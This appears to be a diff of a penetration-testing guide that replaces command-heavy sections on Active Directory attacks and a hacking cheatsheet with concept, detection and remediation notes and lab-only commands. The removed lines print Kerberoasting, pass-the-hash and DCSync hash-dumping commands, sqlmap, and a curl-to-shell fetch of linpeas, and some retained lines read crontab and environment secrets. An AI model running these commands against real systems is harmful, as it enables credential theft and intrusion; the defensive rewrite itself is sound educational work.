@@ -2,61 +2,28 @@
 
 ## Active Directory Attacks
 
-```bash
-# AD is the most common target in enterprise pen tests
-# Most Windows networks use AD for authentication
+**Practise safely — concepts, detection and fixes (no commands):**
 
-# Enumeration (from Linux with valid creds)
-impacket-GetADUsers -all -dc-ip 192.168.1.10 DOMAIN/user:password
-impacket-GetUserSPNs DOMAIN/user:password -dc-ip 192.168.1.10  # Kerberoastable accounts
-ldapsearch -x -H ldap://192.168.1.10 -D "user@domain" -w "password" -b "DC=domain,DC=com"
+- **Offline password cracking.** Once password hashes are stolen, an attacker guesses passwords offline, where no lockout applies. **Practise:** TryHackMe / Hack The Box rooms, using only the hashes the room gives you. **Detect:** the cracking itself is invisible — detect the hash theft that comes first (unexpected access to credential stores or LSASS). **Fix:** slow, salted password hashing (for example bcrypt or Argon2), long passphrases, MFA, and banned-password lists.
+- **Active Directory attacks (Kerberoasting, pass-the-hash, DCSync).** See **Penetration Testing › Advanced › Active Directory Attacks** for the concepts. **Practise:** TryHackMe / Hack The Box Active Directory rooms, or your own lab domain. **Detect:** Event ID 4662 showing directory replication by an account that is not a domain controller, unusual Event ID 4769 service-ticket requests, and Sysmon Event ID 10 on LSASS. **Fix:** restrict replication rights, the Protected Users group, Credential Guard, Windows LAPS, and a tiered admin model.
 
-# BloodHound — visualize AD attack paths
-# Collect data (SharpHound on Windows, bloodhound-python on Linux)
-bloodhound-python -u user -p pass -d domain.com -c All -ns 192.168.1.10
-# Open BloodHound → Import → Find shortest path to Domain Admin
-
-# Kerberoasting — crack service account hashes
-impacket-GetUserSPNs DOMAIN/user:pass -dc-ip 192.168.1.10 -request
-hashcat -m 13100 spn-hashes.txt /usr/share/wordlists/rockyou.txt
-
-# Pass-the-Hash (NTLM)
-evil-winrm -i 192.168.1.10 -u administrator -H "NTLM_HASH"
-impacket-psexec DOMAIN/admin@192.168.1.10 -hashes :NTLM_HASH
-
-# DCSync — dump all domain hashes (requires DC replication privileges)
-impacket-secretsdump DOMAIN/admin@192.168.1.10 -hashes :NTLM_HASH
-```
+Only test systems you own or have written permission to test.
 
 ## Ethical Hacking Cheatsheet
 
 ```bash
+# Only test systems you own or have written permission to test.
 # ── RECON ─────────────────────────────────────────────────
-theHarvester -d target.com -b all   # Email/subdomain harvesting
-shodan search org:"Target Corp"     # Internet-exposed assets
-amass enum -d target.com            # Subdomain enumeration
-whois target.com                    # Domain registration info
-curl "https://crt.sh/?q=%.target.com&output=json" | jq '.[].name_value' | sort -u
+whois lab.example                    # your lab DNS only — Domain registration info
 
 # ── SCANNING ──────────────────────────────────────────────
-nmap -sV -sC -p- --min-rate=1000 target > scan.txt
-nikto -h https://target.com -output nikto.txt
-nuclei -u https://target.com -severity critical,high
+nmap -sV -sC -p- --min-rate=1000 10.10.10.5 > scan.txt  # your lab VM only
 
 # ── WEB TESTING ───────────────────────────────────────────
-gobuster dir -u https://target -w /usr/share/wordlists/dirb/common.txt
-wfuzz -c -z file,wordlist.txt --hc 404 https://target/FUZZ
-sqlmap -u "https://target/page?id=1" --dbs --batch
-ffuf -u https://target/FUZZ -w wordlist.txt
-
-# ── EXPLOITATION ──────────────────────────────────────────
-msfconsole                          # Start Metasploit
-searchsploit apache 2.4             # Search ExploitDB
-python3 exploit.py target 443       # Custom exploit
+gobuster dir -u http://10.10.10.5 -w /usr/share/wordlists/dirb/common.txt  # your lab VM only
+ffuf -u http://10.10.10.5/FUZZ -w wordlist.txt  # your lab VM only
 
 # ── POST-EXPLOITATION ─────────────────────────────────────
-# Linux privesc enumeration
-curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh
 find / -perm -4000 2>/dev/null      # SUID binaries
 sudo -l                             # Sudo privileges
 cat /etc/crontab                    # Cron jobs
@@ -68,3 +35,13 @@ env                                  # Environment variables (check for secrets)
 #   - Title, CVSS Score, Evidence/PoC, Impact, Remediation
 # Appendix: Tools used, scope, methodology
 ```
+
+**Practise safely — concepts, detection and fixes (no commands):**
+
+- **SQL injection.** The attacker puts SQL syntax into an input that the application pastes into a database query, so the database runs the attacker's logic. Testing tools automate this. **Practise:** PortSwigger Web Security Academy SQL injection labs, or DVWA / OWASP Juice Shop on your own lab VM. **Detect:** spikes in database errors, and WAF logs showing injection patterns. **Fix:** parameterised queries, input validation, least-privilege database accounts, and a WAF.
+- **Automated vulnerability and service scanners.** These tools send many requests to find known weaknesses or misconfigurations. **Practise:** against your own lab VM only. **Detect:** bursts of requests and errors, scanner signatures in web logs, and IDS alerts. **Fix:** patch known issues, remove default content and unused services, and rate-limit and monitor.
+- **OSINT and passive recon.** Public sources (DNS, certificate logs, search engines, internet-wide scan data) show what an organisation exposes. **Practise:** TryHackMe OSINT rooms, or a domain you have written permission to assess — and collect only what the engagement needs. **Detect:** passive recon is largely invisible to the target, so defenders watch their own attack surface instead. **Fix:** monitor certificate transparency and DNS for unknown hosts, remove stale subdomains, and limit the staff and system details published online.
+- **Exploitation frameworks and exploit code.** See **Ethical Hacking › Intermediate › Metasploit Framework** for the concepts. **Practise:** TryHackMe / Hack The Box rooms, or your own lab VM. **Detect:** unusual outbound connections and odd child processes. **Fix:** patching, egress filtering, and least privilege.
+- **Running a script straight from the internet.** Piping a downloaded script into a shell runs code you haven't read. **Practise:** copy enumeration scripts into your lab VM, read them, then run them there. **Fix:** download, verify and read a script before you run it.
+
+Only test systems you own or have written permission to test.
